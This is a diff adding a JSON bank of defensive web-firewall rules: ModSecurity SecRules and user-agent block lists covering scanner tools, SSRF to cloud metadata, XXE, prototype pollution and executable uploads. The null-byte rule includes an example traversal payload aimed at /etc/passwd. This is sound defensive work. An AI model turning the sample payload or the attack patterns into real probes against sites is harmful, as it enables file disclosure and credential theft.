+   "id": "wp-login-office-only",
+   "cat": "WordPress",
+   "sev": "high",
+   "title": "WordPress admin only from your office (template)",
+   "summary": "Allows /wp-login.php and /wp-admin/ only from the networks you list; admin-ajax.php stays public.",
+   "details": "<p><b>Edit before applying:</b> replace <code>203.0.113.0/24,198.51.100.10</code> with your office / VPN addresses. This removes brute-force attacks on the login page completely.</p>",
+   "fp": "Editors working from home are blocked unless they use the VPN.",
+   "refs": [
+    {
+     "t": "WordPress hardening",
+     "u": "https://developer.wordpress.org/advanced-administration/security/hardening/"
+    }
+   ],
+   "rule": {
+    "name": "WordPress admin - office only",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)^/(?:wp-login\\.php|wp-admin/)\" \"id:10206,phase:1,deny,status:403,t:none,log,msg:'WordPress admin from outside the office',tag:'castilo-bank',chain\"\nSecRule REQUEST_FILENAME \"!@streq /wp-admin/admin-ajax.php\" \"chain\"\nSecRule REMOTE_ADDR \"!@ipMatch 203.0.113.0/24,198.51.100.10\" \"t:none\""
+    }
+   }
+  },
+  {
+   "id": "bots-vuln-scanners",
+   "cat": "Bots and scanners",
+   "sev": "high",
+   "title": "Block vulnerability scanners",
+   "summary": "Blocks sqlmap, Nikto, Nuclei, masscan, ZGrab, Nmap NSE, WPScan, Acunetix, Netsparker, Nessus, OpenVAS, ffuf, gobuster, dirbuster, wfuzz and more.",
+   "details": "<p>The CRS already flags many scanners (rule 913100). This rule blocks a broader, maintained list immediately and cheaply. Real attackers can change the user-agent, but this removes most automated noise from your logs.</p>",
+   "fp": "Your own penetration tests - add the tester's IP as a Trusted IP for the domain.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "Vulnerability scanners",
+    "kind": "block_ua",
+    "action": "deny",
+    "params": {
+     "patterns": "sqlmap\nnikto\nnuclei\nmasscan\nzgrab\nnmap scripting engine\nwpscan\nacunetix\nnetsparker\nnessus\nopenvas\nwfuzz\nffuf\ngobuster\ndirbuster\nferoxbuster\nwhatweb\narachni\njaeles\nxray\nfuxploider\ncommix\nhydra\nzmeu\nmorfeus"
+    }
+   }
+  },
+  {
+   "id": "bots-empty-ua",
+   "cat": "Bots and scanners",
+   "sev": "low",
+   "title": "Block requests without a User-Agent",
+   "summary": "Every browser sends a User-Agent; requests without one are almost always scripts.",
+   "details": "<p>Useful on sites used only by browsers.</p>",
+   "fp": "API clients, uptime monitors and IoT devices sometimes send no User-Agent - do not use on API domains.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "Missing or empty User-Agent",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule &REQUEST_HEADERS:User-Agent \"@eq 0\" \"id:10302,phase:1,deny,status:403,t:none,log,msg:'Missing User-Agent',tag:'castilo-bank',tag:'attack-reputation-scanner',severity:'NOTICE'\"\nSecRule REQUEST_HEADERS:User-Agent \"@rx ^\\s*$\" \"id:10303,phase:1,deny,status:403,t:none,log,msg:'Empty User-Agent',tag:'castilo-bank',tag:'attack-reputation-scanner',severity:'NOTICE'\""
+    }
+   }
+  },
+  {
+   "id": "bots-ai-crawlers",
+   "cat": "Bots and scanners",
+   "sev": "low",
+   "title": "Block AI training crawlers",
+   "summary": "Blocks crawlers that collect content for AI model training: GPTBot, CCBot, ClaudeBot, anthropic-ai, Bytespider, PerplexityBot, meta-externalagent, Diffbot, cohere-ai, Omgilibot, ImagesiftBot.",
+   "details": "<p>Most of these respect <code>robots.txt</code>, which is the polite first step. Use this rule if you want an enforced block. Normal search engines (Googlebot, Bingbot) are not affected.</p>",
+   "fp": "None for normal visitors. You opt out of these AI services indexing your site.",
+   "refs": [
+    {
+     "t": "OpenAI GPTBot",
+     "u": "https://platform.openai.com/docs/bots"
+    },
+    {
+     "t": "Common Crawl CCBot",
+     "u": "https://commoncrawl.org/ccbot"
+    }
+   ],
+   "rule": {
+    "name": "AI training crawlers",
+    "kind": "block_ua",
+    "action": "deny",
+    "params": {
+     "patterns": "GPTBot\nCCBot\nClaudeBot\nanthropic-ai\nBytespider\nPerplexityBot\nmeta-externalagent\nDiffbot\ncohere-ai\nOmgilibot\nImagesiftBot"
+    }
+   }
+  },
+  {
+   "id": "bots-seo-crawlers",
+   "cat": "Bots and scanners",
+   "sev": "low",
+   "title": "Block aggressive SEO crawlers",
+   "summary": "Blocks AhrefsBot, SemrushBot, MJ12bot, DotBot, BLEXBot, PetalBot and DataForSeoBot.",
+   "details": "<p>These crawl heavily and add load without sending visitors. Try <i>Log only</i> first to see how much traffic they cause.</p>",
+   "fp": "You lose data in those SEO tools for your own site.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "Aggressive SEO crawlers",
+    "kind": "block_ua",
+    "action": "deny",
+    "params": {
+     "patterns": "AhrefsBot\nSemrushBot\nMJ12bot\nDotBot\nBLEXBot\nPetalBot\nDataForSeoBot\nSerpstatBot\nMegaIndex"
+    }
+   }
+  },
+  {
+   "id": "proto-trace",
+   "cat": "Protocol hardening",
+   "sev": "medium",
+   "title": "Block TRACE, TRACK and CONNECT",
+   "summary": "TRACE/TRACK reflect requests (cross-site tracing); CONNECT is used to abuse open proxies.",
+   "details": "<p>No web application needs these methods.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "OWASP WSTG - HTTP methods",
+     "u": "https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/02-Configuration_and_Deployment_Management_Testing/06-Test_HTTP_Methods"
+    }
+   ],
+   "rule": {
+    "name": "TRACE / TRACK / CONNECT",
+    "kind": "block_method",
+    "action": "deny",
+    "params": {
+     "methods": "TRACE TRACK CONNECT"
+    }
+   }
+  },
+  {
+   "id": "proto-webdav",
+   "cat": "Protocol hardening",
+   "sev": "medium",
+   "title": "Block WebDAV methods",
+   "summary": "Blocks PROPFIND, PROPPATCH, MKCOL, COPY, MOVE, LOCK, UNLOCK and SEARCH.",
+   "details": "<p>WebDAV is rarely used on public websites and has a long history of vulnerabilities (e.g. IIS WebDAV).</p>",
+   "fp": "Nextcloud, ownCloud, SharePoint and other file-sync apps need WebDAV - do not use on those domains.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "WebDAV methods",
+    "kind": "block_method",
+    "action": "deny",
+    "params": {
+     "methods": "PROPFIND PROPPATCH MKCOL COPY MOVE LOCK UNLOCK SEARCH"
+    }
+   }
+  },
+  {
+   "id": "proto-methods-allowlist",
+   "cat": "Protocol hardening",
+   "sev": "medium",
+   "title": "Allow only GET, HEAD, POST and OPTIONS",
+   "summary": "Strict method allow-list for ordinary websites.",
+   "details": "<p>Good for brochure sites, CMSs and portals.</p>",
+   "fp": "REST APIs that use PUT, PATCH or DELETE will break - do not use on API domains.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "Method allow-list (GET/HEAD/POST/OPTIONS)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_METHOD \"!@rx ^(?:GET|HEAD|POST|OPTIONS)$\" \"id:10403,phase:1,deny,status:403,t:none,log,msg:'HTTP method not allowed',tag:'castilo-bank',tag:'attack-protocol',severity:'WARNING'\""
+    }
+   }
+  },
+  {
+   "id": "proto-null-byte",
+   "cat": "Protocol hardening",
+   "sev": "high",
+   "title": "Block null bytes in the URL",
+   "summary": "Blocks %00 anywhere in the request URI - used to truncate file names.",
+   "details": "<p>Classic trick: <code>download.php?file=../../etc/passwd%00.pdf</code>.</p>",
+   "fp": "None.",
+   "refs": [
+    {
+     "t": "OWASP Core Rule Set",
+     "u": "https://coreruleset.org/docs/"
+    }
+   ],
+   "rule": {
+    "name": "Null byte in URL",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_URI_RAW \"@rx %00\" \"id:10404,phase:1,deny,status:403,t:none,log,msg:'Null byte in URL',tag:'castilo-bank',tag:'attack-protocol',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "inj-ssrf-metadata",
+   "cat": "Injection and abuse",
+   "sev": "critical",
+   "title": "Block SSRF to cloud metadata services",
+   "summary": "Blocks parameters that point at 169.254.169.254, metadata.google.internal and other instance-metadata addresses.",
+   "details": "<p>Server-side request forgery against the metadata service steals cloud credentials (the Capital One breach). Also relevant on CloudStack, whose virtual router serves metadata on the default gateway.</p>",
+   "fp": "None for public sites.",
+   "refs": [
+    {
+     "t": "OWASP: SSRF",
+     "u": "https://owasp.org/www-community/attacks/Server_Side_Request_Forgery"
+    }
+   ],
+   "rule": {
+    "name": "SSRF to cloud metadata",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule ARGS|REQUEST_BODY|REQUEST_HEADERS:X-Forwarded-Host \"@rx (?i)(?:169\\.254\\.169\\.254|0xa9fea9fe|2852039166|metadata\\.google\\.internal|100\\.100\\.100\\.200|fd00:ec2::254|instance-data)\" \"id:10501,phase:2,deny,status:403,t:none,log,msg:'SSRF to instance metadata',tag:'castilo-bank',tag:'attack-ssrf',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "inj-prototype-pollution",
+   "cat": "Injection and abuse",
+   "sev": "high",
+   "title": "Block JavaScript prototype pollution",
+   "summary": "Blocks __proto__ and constructor.prototype in parameter names and JSON bodies.",
+   "details": "<p>Prototype pollution in Node.js back-ends can lead to authentication bypass or code execution.</p>",
+   "fp": "Very low.",
+   "refs": [
+    {
+     "t": "OWASP: Prototype pollution prevention",
+     "u": "https://cheatsheetseries.owasp.org/cheatsheets/Prototype_Pollution_Prevention_Cheat_Sheet.html"
+    }
+   ],
+   "rule": {
+    "name": "Prototype pollution",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule ARGS_NAMES|ARGS|REQUEST_BODY \"@rx (?:__proto__|constructor\\s*\\[\\s*.?prototype|constructor\\.prototype)\" \"id:10502,phase:2,deny,status:403,t:none,log,msg:'Prototype pollution',tag:'castilo-bank',tag:'attack-nodejs',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "inj-xxe",
+   "cat": "Injection and abuse",
+   "sev": "high",
+   "title": "Block XML external entities (XXE)",
+   "summary": "Blocks XML bodies that declare external entities (<!ENTITY ... SYSTEM / PUBLIC).",
+   "details": "<p>XXE reads local files or makes the server fetch internal URLs through the XML parser.</p>",
+   "fp": "Applications that legitimately upload XML with DOCTYPE entity declarations (rare).",
+   "refs": [
+    {
+     "t": "OWASP: XXE prevention",
+     "u": "https://cheatsheetseries.owasp.org/cheatsheets/XML_External_Entity_Prevention_Cheat_Sheet.html"
+    }
+   ],
+   "rule": {
+    "name": "XML external entity (XXE)",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_BODY \"@rx (?i)<!ENTITY[^>]+(?:SYSTEM|PUBLIC)\" \"id:10503,phase:2,deny,status:403,t:none,log,msg:'XML external entity',tag:'castilo-bank',tag:'attack-injection-generic',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "inj-upload-executables",
+   "cat": "Injection and abuse",
+   "sev": "critical",
+   "title": "Block uploads of scripts and executables",
+   "summary": "Blocks multipart uploads whose file name ends in .php, .phtml, .phar, .jsp, .asp(x), .exe, .sh, .cgi, .pl, .py.",
+   "details": "<p>Stops web-shell uploads through vulnerable upload forms.</p>",
+   "fp": "Sites where users really upload code or installers.",
+   "refs": [
+    {
+     "t": "OWASP: File upload",
+     "u": "https://cheatsheetseries.owasp.org/cheatsheets/File_Upload_Cheat_Sheet.html"
+    }
+   ],
+   "rule": {
+    "name": "Script / executable uploads",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule FILES \"@rx (?i)\\.(?:php[0-9]?|phtml|phar|pht|jsp|jspx|asp|aspx|ashx|exe|dll|sh|bash|cgi|pl|py)$\" \"id:10504,phase:2,deny,status:403,t:none,log,msg:'Executable file upload',tag:'castilo-bank',tag:'attack-rce',severity:'CRITICAL'\""
+    }
+   }
+  },
+  {
+   "id": "inj-ssti",
+   "cat": "Injection and abuse",
+   "sev": "medium",
+   "title": "Detect server-side template injection (log only)",
+   "summary": "Logs {{...}}, ${...} and <%= %> expressions in parameters - useful to spot SSTI probes.",
+   "details": "<p>Template injection in Jinja2, Twig, Freemarker or ERB can lead to code execution. Shipped as <b>Log only</b> because some apps (e.g. template editors) post such text legitimately; switch to Block after watching Security events.</p>",
+   "fp": "Medium - CMS template editors and code snippets.",
+   "refs": [
+    {
+     "t": "PortSwigger: SSTI",
+     "u": "https://portswigger.net/web-security/server-side-template-injection"
+    }
+   ],
+   "rule": {
+    "name": "Template injection probes (log)",
+    "kind": "raw",
+    "action": "log",
+    "params": {
+     "seclang": "SecRule ARGS \"@rx (?:\\{\\{[^}]{1,80}\\}\\}|\\$\\{[^}]{1,80}\\}|<%=[^%]{1,80}%>)\" \"id:10505,phase:2,pass,t:none,log,msg:'Possible template injection',tag:'castilo-bank',tag:'attack-injection-generic',severity:'NOTICE'\""
+    }
+   }
+  },
+  {
+   "id": "acl-admin-office-only",
+   "cat": "Access control",
+   "sev": "high",
+   "title": "Admin area only from your office (template)",
+   "summary": "Allows /admin only from the networks you list.",
+   "details": "<p><b>Edit before applying:</b> replace <code>/admin</code> with your admin path and the IPs with your office / VPN ranges.</p>",
+   "fp": "Admins outside the listed networks are blocked.",
+   "refs": [
+    {
+     "t": "OWASP: Access control",
+     "u": "https://owasp.org/Top10/A01_2021-Broken_Access_Control/"
+    }
+   ],
+   "rule": {
+    "name": "Admin area - office only",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@beginsWith /admin\" \"id:10601,phase:1,deny,status:403,t:none,log,msg:'Admin area from outside the office',tag:'castilo-bank',chain\"\nSecRule REMOTE_ADDR \"!@ipMatch 203.0.113.0/24,198.51.100.10\" \"t:none\""
+    }
+   }
+  },
+  {
+   "id": "acl-api-no-browser-docs",
+   "cat": "Access control",
+   "sev": "medium",
+   "title": "Hide API documentation (Swagger / OpenAPI)",
+   "summary": "Blocks /swagger, /swagger-ui, /api-docs, /openapi.json and /v3/api-docs.",
+   "details": "<p>Public API documentation gives attackers a full map of your endpoints and parameters.</p>",
+   "fp": "Public APIs that intentionally publish their docs.",
+   "refs": [
+    {
+     "t": "OWASP API Security Top 10",
+     "u": "https://owasp.org/API-Security/"
+    }
+   ],
+   "rule": {
+    "name": "API documentation endpoints",
+    "kind": "raw",
+    "action": "deny",
+    "params": {
+     "seclang": "SecRule REQUEST_FILENAME \"@rx (?i)^/(?:swagger(?:-ui)?(?:/|\\.html|\\.json|$)|api-docs|v[23]/api-docs|openapi\\.(?:json|ya?ml))\" \"id:10602,phase:1,deny,status:403,t:none,log,msg:'API documentation requested',tag:'castilo-bank',tag:'attack-disclosure',severity:'WARNING'\""
+    }
+   }
+  }
+ ]
+}
